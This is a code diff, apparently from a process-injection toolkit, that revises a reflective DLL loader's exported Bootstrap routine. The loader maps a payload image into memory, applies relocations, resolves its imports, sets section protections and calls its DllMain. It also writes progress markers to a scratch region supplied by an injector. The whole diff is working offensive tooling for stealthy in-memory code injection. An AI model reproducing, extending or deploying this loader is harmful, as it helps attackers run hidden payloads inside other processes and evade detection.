@@ -6,6 +6,7 @@
 
 typedef HMODULE (WINAPI *pfn_LoadLibraryA)(LPCSTR);
 typedef FARPROC (WINAPI *pfn_GetProcAddress)(HMODULE, LPCSTR);
+typedef DWORD   (WINAPI *pfn_GetLastError)(void);
 typedef LPVOID  (WINAPI *pfn_VirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
 typedef BOOL    (WINAPI *pfn_VirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
 typedef LONG    (NTAPI  *pfn_NtFlushInstructionCache)(HANDLE, PVOID, ULONG);
@@ -14,6 +15,7 @@ typedef BOOL    (WINAPI *pfn_DllMain)(HINSTANCE, DWORD, LPVOID);
 typedef struct {
     pfn_LoadLibraryA              LoadLibraryA;
     pfn_GetProcAddress            GetProcAddress;
+    pfn_GetLastError              GetLastError;
     pfn_VirtualAlloc              VirtualAlloc;
     pfn_VirtualProtect            VirtualProtect;
     pfn_NtFlushInstructionCache   NtFlushInstructionCache;
@@ -23,47 +25,26 @@ typedef struct {
     *(volatile BYTE *)((BYTE *)(scratchBase) + BOOTSTRAP_MARKER_OFFSET) = (BYTE)(step); \
 } while (0)
 
-// get_caller_ip stays noinline: inlined into Bootstrap it would return an ntdll address, and the MZ scan would crash.
-static __attribute__((noinline)) ULONG_PTR get_caller_ip(void)
-{
-    return (ULONG_PTR)__builtin_return_address(0);
-}
-
-static ULONG_PTR locate_own_image_base(void)
-{
-    ULONG_PTR imageBase = get_caller_ip();
-    while (imageBase > 0) {
-        PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)imageBase;
-        if (dos->e_magic == IMAGE_DOS_SIGNATURE) {
-            LONG lfanew = dos->e_lfanew;
-            if (lfanew > 0 && lfanew < 0x1000) {
-                PIMAGE_NT_HEADERS64 nt =
-                    (PIMAGE_NT_HEADERS64)(imageBase + (ULONG_PTR)lfanew);
-                if (nt->Signature == IMAGE_NT_SIGNATURE) return imageBase;
-            }
-        }
-        imageBase--;
-    }
-    return 0;
-}
-
 // read_bootstrap_params takes imports from the injector, which created the target, instead of walking the PEB.
 static BOOL read_bootstrap_params(LPVOID lpParameter, resolved_imports *out,
-                                  ULONG_PTR *outScratchBase)
+                                  ULONG_PTR *outScratchBase, ULONG_PTR *outPayloadBase)
 {
     if (!lpParameter) return FALSE;
 
     BootstrapParams *params = (BootstrapParams *)lpParameter;
     *outScratchBase = params->scratch_base;
+    *outPayloadBase = params->payload_base;
     out->LoadLibraryA = (pfn_LoadLibraryA)params->LoadLibraryA;
     out->GetProcAddress = (pfn_GetProcAddress)params->GetProcAddress;
+    out->GetLastError = (pfn_GetLastError)params->GetLastError;
     out->VirtualAlloc = (pfn_VirtualAlloc)params->VirtualAlloc;
     out->VirtualProtect = (pfn_VirtualProtect)params->VirtualProtect;
     out->NtFlushInstructionCache =
         (pfn_NtFlushInstructionCache)params->NtFlushInstructionCache;
 
-    return *outScratchBase && out->LoadLibraryA && out->GetProcAddress && out->VirtualAlloc &&
-           out->VirtualProtect && out->NtFlushInstructionCache;
+    return *outScratchBase && *outPayloadBase && out->LoadLibraryA && out->GetProcAddress &&
+           out->GetLastError && out->VirtualAlloc && out->VirtualProtect &&
+           out->NtFlushInstructionCache;
 }
 
 static BYTE *allocate_and_copy_image(ULONG_PTR oldBase,
@@ -131,44 +112,51 @@ static void apply_base_relocations(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt)
     }
 }
 
-static void link_iat(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
-                     const resolved_imports *imp)
+static BOOL link_iat(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
+                     const resolved_imports *imp, DWORD *outErr)
 {
     DWORD impSize = newNt->OptionalHeader
         .DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT].Size;
     DWORD impRva = newNt->OptionalHeader
         .DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT].VirtualAddress;
-    if (impSize == 0 || impRva == 0) return;
+    if (impSize == 0 || impRva == 0) return TRUE;
 
     PIMAGE_IMPORT_DESCRIPTOR desc =
         (PIMAGE_IMPORT_DESCRIPTOR)(newBase + impRva);
     while (desc->Name) {
         const char *modName = (const char *)(newBase + desc->Name);
         HMODULE hMod = imp->LoadLibraryA(modName);
-        if (hMod) {
-            DWORD origRva = desc->OriginalFirstThunk
-                ? desc->OriginalFirstThunk : desc->FirstThunk;
-            PIMAGE_THUNK_DATA origThunk =
-                (PIMAGE_THUNK_DATA)(newBase + origRva);
-            PIMAGE_THUNK_DATA thunk =
-                (PIMAGE_THUNK_DATA)(newBase + desc->FirstThunk);
-            while (origThunk->u1.AddressOfData) {
-                FARPROC fn;
-                if (IMAGE_SNAP_BY_ORDINAL(origThunk->u1.Ordinal)) {
-                    fn = imp->GetProcAddress(hMod,
-                        (LPCSTR)(origThunk->u1.Ordinal & 0xFFFF));
-                } else {
-                    PIMAGE_IMPORT_BY_NAME ibn = (PIMAGE_IMPORT_BY_NAME)
-                        (newBase + origThunk->u1.AddressOfData);
-                    fn = imp->GetProcAddress(hMod, ibn->Name);
-                }
-                thunk->u1.Function = (ULONG_PTR)fn;
-                origThunk++;
-                thunk++;
+        if (!hMod) {
+            *outErr = imp->GetLastError();
+            return FALSE;
+        }
+        DWORD origRva = desc->OriginalFirstThunk
+            ? desc->OriginalFirstThunk : desc->FirstThunk;
+        PIMAGE_THUNK_DATA origThunk =
+            (PIMAGE_THUNK_DATA)(newBase + origRva);
+        PIMAGE_THUNK_DATA thunk =
+            (PIMAGE_THUNK_DATA)(newBase + desc->FirstThunk);
+        while (origThunk->u1.AddressOfData) {
+            FARPROC fn;
+            if (IMAGE_SNAP_BY_ORDINAL(origThunk->u1.Ordinal)) {
+                fn = imp->GetProcAddress(hMod,
+                    (LPCSTR)(origThunk->u1.Ordinal & 0xFFFF));
+            } else {
+                PIMAGE_IMPORT_BY_NAME ibn = (PIMAGE_IMPORT_BY_NAME)
+                    (newBase + origThunk->u1.AddressOfData);
+                fn = imp->GetProcAddress(hMod, ibn->Name);
             }
+            if (!fn) {
+                *outErr = imp->GetLastError();
+                return FALSE;
+            }
+            thunk->u1.Function = (ULONG_PTR)fn;
+            origThunk++;
+            thunk++;
         }
         desc++;
     }
+    return TRUE;
 }
 
 static void set_section_protections(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
@@ -191,31 +179,29 @@ static void set_section_protections(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
     }
 }
 
-// invoke_dllmain passes the scratch base as lpReserved, the one DllMain argument free to carry it.
+// invoke_dllmain passes the full BootstrapParams as lpReserved, the one DllMain argument free to carry it.
 static ULONG_PTR invoke_dllmain(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
-                                 ULONG_PTR scratchBase)
+                                 LPVOID params)
 {
     pfn_DllMain pDllMain =
         (pfn_DllMain)(newBase + newNt->OptionalHeader.AddressOfEntryPoint);
-    pDllMain((HINSTANCE)newBase, DLL_PROCESS_ATTACH, (LPVOID)scratchBase);
+    pDllMain((HINSTANCE)newBase, DLL_PROCESS_ATTACH, params);
     return (ULONG_PTR)newBase;
 }
 
 __declspec(dllexport) ULONG_PTR WINAPI Bootstrap(LPVOID lpParameter)
 {
-    ULONG_PTR imageBase = locate_own_image_base();
-    if (imageBase == 0) return 0;
-
     resolved_imports imp;
     ULONG_PTR scratchBase = 0;
-    if (!read_bootstrap_params(lpParameter, &imp, &scratchBase)) {
+    ULONG_PTR payloadBase = 0;
+    if (!read_bootstrap_params(lpParameter, &imp, &scratchBase, &payloadBase)) {
         if (scratchBase) MARK(scratchBase, BOOTSTRAP_MARK_ERR_IMPORTS);
         return 0;
     }
     MARK(scratchBase, BOOTSTRAP_MARK_IMPORTS_OK);
 
     PIMAGE_NT_HEADERS64 newNt;
-    BYTE *newBase = allocate_and_copy_image(imageBase, &imp, &newNt);
+    BYTE *newBase = allocate_and_copy_image(payloadBase, &imp, &newNt);
     if (!newBase) {
         MARK(scratchBase, BOOTSTRAP_MARK_ERR_ALLOC);
         return 0;
@@ -225,7 +211,12 @@ __declspec(dllexport) ULONG_PTR WINAPI Bootstrap(LPVOID lpParameter)
     apply_base_relocations(newBase, newNt);
     MARK(scratchBase, BOOTSTRAP_MARK_RELOCATED);
 
-    link_iat(newBase, newNt, &imp);
+    DWORD linkErr = 0;
+    if (!link_iat(newBase, newNt, &imp, &linkErr)) {
+        *(volatile DWORD *)(scratchBase + BOOTSTRAP_WIN32_ERR_OFFSET) = linkErr;
+        MARK(scratchBase, BOOTSTRAP_MARK_ERR_LINK);
+        return 0;
+    }
     MARK(scratchBase, BOOTSTRAP_MARK_IMPORTS_FIXED);
 
     set_section_protections(newBase, newNt, &imp);
@@ -234,7 +225,7 @@ __declspec(dllexport) ULONG_PTR WINAPI Bootstrap(LPVOID lpParameter)
     imp.NtFlushInstructionCache((HANDLE)-1, NULL, 0);
     MARK(scratchBase, BOOTSTRAP_MARK_CACHE_FLUSHED);
 
-    ULONG_PTR result = invoke_dllmain(newBase, newNt, scratchBase);
+    ULONG_PTR result = invoke_dllmain(newBase, newNt, lpParameter);
     MARK(scratchBase, BOOTSTRAP_MARK_DONE);
     return result;
 }
